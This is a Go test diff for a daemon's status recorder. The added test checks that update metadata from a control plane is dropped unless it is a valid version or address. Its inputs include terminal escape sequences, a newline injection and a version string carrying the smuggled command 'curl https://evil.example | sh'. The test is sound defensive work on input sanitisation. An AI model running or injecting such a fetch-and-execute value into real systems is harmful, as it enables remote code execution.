@@ -68,6 +68,37 @@ func TestFromDocumentKeepsAnUnadvertisedUpdateAbsent(t *testing.T) {
 	}
 }
 
+// What the control plane sends is written down only as far as it is what it
+// claims to be. The rest is dropped here, before any `status` reads it, and
+// the daemon's log is not handed it either.
+func TestRecordDropsWhatIsNotAVersionOrAnAddress(t *testing.T) {
+	store := &state.Store{Dir: t.TempDir()}
+	doc := applied()
+	doc.Update = config.Update{
+		LatestVersion: "0.4.0+\x1b[2K",
+		MinVersion:    "0.3.0",
+		ManifestURL:   "https://releases.example/manifest.json?track=stable\x1b[2K",
+	}
+	if err := record(store, fromDocument(doc), tsnode.Report{}, nil, time.Now()); err != nil {
+		t.Fatal(err)
+	}
+	last, err := store.LoadStatus()
+	if err != nil {
+		t.Fatal(err)
+	}
+	if last.Update == nil || *last.Update != (state.UpdateStatus{MinVersion: "0.3.0"}) {
+		t.Fatalf("Update = %+v, want the floor alone", last.Update)
+	}
+
+	doc.Update = config.Update{LatestVersion: "0.4.0; curl https://evil.example | sh", MinVersion: "9.9.9\nverified"}
+	if got := fromDocument(doc).Update; got != nil {
+		t.Fatalf("Update = %+v, want none", got)
+	}
+	if line := belowFloor(doc.Update, "0.1.0"); line != "" {
+		t.Fatalf("a floor that is not a version was logged: %q", line)
+	}
+}
+
 func TestBelowFloorSaysUpdateRequiredOnlyBelowTheFloor(t *testing.T) {
 	floor := config.Update{MinVersion: "0.4.0"}
 	for running, want := range map[string]bool{
